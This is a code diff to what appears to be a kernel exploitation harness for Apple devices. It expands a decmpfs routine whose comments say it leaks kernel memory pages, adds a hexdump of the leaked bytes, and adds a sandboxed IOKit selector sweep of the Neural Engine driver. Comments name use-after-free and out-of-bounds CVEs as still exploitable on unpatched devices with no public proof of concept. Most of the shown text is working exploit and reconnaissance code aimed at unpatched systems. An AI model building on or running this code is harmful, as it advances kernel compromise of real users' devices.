@@ -2161,8 +2161,8 @@ static void decmpfs_abyss(void)
     const char *cpath = path.UTF8String;
 
     // CHUNKS 1-byte-ish stored chunks; each 64kB chunk leaks pages 1-3
-    const int CHUNKS = 8;
-    const size_t CHUNK = 65536, SIZE = CHUNKS * CHUNK;
+    const int CHUNKS = 32;
+    const size_t CHUNK = 65536, SIZE = (size_t)CHUNKS * CHUNK;
     uint32_t table = (CHUNKS + 1) * 4;
     uint8_t rsrc[4096]; memset(rsrc, 0, sizeof(rsrc));
     memcpy(rsrc, &table, 4);
@@ -2193,6 +2193,13 @@ static void decmpfs_abyss(void)
             t ^= m[c * CHUNK + p];
     printf("[i] abyss: touched, t=%#x scanning...\n", t);
     decmpfs_scan_leak("abyss", m, SIZE, CHUNK, CHUNK/4, CHUNK);
+    // hexdump first leaked qwords for manual inspection
+    printf("[i] abyss: sample:");
+    for (int c = 0; c < 2; c++) {
+        printf("\n  chunk%d:", c);
+        for (int i = 0; i < 64; i++) printf("%02x", m[c*CHUNK + CHUNK/4 + i]);
+    }
+    printf("\n");
     munmap(m, SIZE);
     close(mfd);
     unlink(cpath);
@@ -2222,13 +2229,14 @@ static void decmpfs_rsrc_fuzz(void)
 
     uint8_t rsrc[3800];
     char tag[96];
-    int iter = 0;
+    int iter = 0, attempts = 0;
 
     // Phase A: fixed 8-entry table, mutate each offset position independently
     for (unsigned t = 0; t < sizeof(TYPES)/sizeof(TYPES[0]); t++) {
         for (unsigned u = 0; u < sizeof(USZ)/sizeof(USZ[0]); u++) {
             for (unsigned pos = 0; pos < 8; pos++) {
                 for (unsigned e = 0; e < sizeof(EO)/sizeof(EO[0]); e++) {
+                    attempts++;
                     memset(rsrc, 0, sizeof(rsrc));
                     uint32_t table = 9 * 4; // 8 chunks + terminator-ish
                     memcpy(rsrc, &table, 4);
@@ -2244,9 +2252,23 @@ static void decmpfs_rsrc_fuzz(void)
                     size_t rlen = table + 64;
 
                     int mk = decmpfs_mkfile(cpath, TYPES[t], USZ[u], rsrc, rlen, NULL, 0);
-                    if (mk != 0) continue;
+                    if (mk != 0) {
+                        if (attempts <= 24) {
+                            printf("[i] rsrcfz: mkfail att=%d t=%d u=%llu mk=%d errno=%d\n",
+                                   attempts, TYPES[t], (unsigned long long)USZ[u], mk, errno);
+                            fflush(stdout);
+                        }
+                        continue;
+                    }
                     int mfd = open(cpath, O_RDONLY);
-                    if (mfd < 0) { unlink(cpath); continue; }
+                    if (mfd < 0) {
+                        if (attempts <= 24) {
+                            printf("[i] rsrcfz: openfail att=%d t=%d errno=%d\n",
+                                   attempts, TYPES[t], errno);
+                            fflush(stdout);
+                        }
+                        unlink(cpath); continue;
+                    }
                     size_t msz = (USZ[u] > 0 && USZ[u] < (256*1024)) ? (size_t)USZ[u] : 65536;
                     if (msz < 4096) msz = 4096;
                     uint8_t *m = mmap(NULL, msz, PROT_READ, MAP_PRIVATE, mfd, 0);
@@ -2268,7 +2290,7 @@ static void decmpfs_rsrc_fuzz(void)
             }
         }
     }
-    printf("[i] rsrcfz: phase A done iter=%d\n", iter);
+    printf("[i] rsrcfz: phase A done iter=%d attempts=%d\n", iter, attempts);
 
     // Phase B: random table_size + random offsets blob
     srand(0xC0FFEE);
@@ -2294,6 +2316,55 @@ static void decmpfs_rsrc_fuzz(void)
         if ((i & 0x3f) == 0) { printf("[i] rsrcfz rand iter=%d\n", i); fflush(stdout); }
     }
     printf("[i] rsrcfz: fuzz done\n");
+}
+
+// ===== ANE H11ANEIn DirectPath recon =====
+// census proved type1 opens from sandbox. CVE-2026-28928 (UAF),
+// 43748/84494/112696 (OOB writes) live in this kext, fixed only in 27.2
+// => alive on XS forever. No public PoC -> map the selector surface first.
+static void ane_recon(void)
+{
+    printf("[i] ane: H11ANEIn selector recon start\n");
+    io_iterator_t it = 0;
+    if (IOServiceGetMatchingServices(kIOMainPortDefault,
+            IOServiceMatching("H11ANEIn"), &it) != KERN_SUCCESS) {
+        printf("[i] ane: no H11ANEIn service\n"); return;
+    }
+    io_service_t svc = IOIteratorNext(it);
+    IOObjectRelease(it);
+    if (!svc) { printf("[i] ane: no instance\n"); return; }
+
+    for (uint32_t type = 0; type <= 3; type++) {
+        io_connect_t c = 0;
+        kern_return_t okr = IOServiceOpen(svc, mach_task_self(), type, &c);
+        printf("[i] ane: open type=%u kr=%#x conn=%#x\n", type, okr, c);
+        if (okr != KERN_SUCCESS || !c) continue;
+
+        // struct-method selmap: 256B zeroed in, 256B out
+        uint8_t in[256]; memset(in, 0, sizeof(in));
+        uint8_t out[256]; size_t osz;
+        for (uint32_t sel = 0; sel <= 63; sel++) {
+            memset(out, 0, sizeof(out)); osz = sizeof(out);
+            kern_return_t kr = IOConnectCallStructMethod(c, sel, in, sizeof(in), out, &osz);
+            if (kr != 0xe00002c7 /*kIOReturnUnsupported*/)
+                printf("[i] ane: type%u sel%-3u struct kr=%#x osz=%lu\n",
+                       type, sel, kr, (unsigned long)osz);
+            fflush(stdout);
+        }
+        // scalar-method selmap: 4 scalar inputs
+        uint64_t sv[4] = {0,1,2,3}; uint64_t so[16]; uint32_t sc;
+        for (uint32_t sel = 0; sel <= 63; sel++) {
+            memset(so, 0, sizeof(so)); sc = 16;
+            kern_return_t kr = IOConnectCallScalarMethod(c, sel, sv, 4, so, &sc);
+            if (kr != 0xe00002c7)
+                printf("[i] ane: type%u sel%-3u scalar kr=%#x sc=%u so0=%#llx\n",
+                       type, sel, kr, sc, (unsigned long long)so[0]);
+            fflush(stdout);
+        }
+        IOServiceClose(c);
+    }
+    IOObjectRelease(svc);
+    printf("[i] ane: recon done\n");
 }
 
 static void jpeg_fuzz43816(void)
@@ -2717,6 +2788,7 @@ static void ds_probe(void)
         jpeg_fuzz43816();          // 43816 JPEG UAF - alive on 18.7.8, hottest lead
         ave_raw_probes();          // 64747 raw userclient (cheap, expect e00002e2)
         ave_recon();               // 64747 VT HEVC 10-bit multipass dims fuzz
+        ane_recon();               // ANE DirectPath selmap - 28928/43748/84494/112696 live
         // trimmed: ipv6_recon (28972 needs root), cmsg/groom/mcast already clean
         printf("[i] AVETest: slim sweep finished\n");
     });
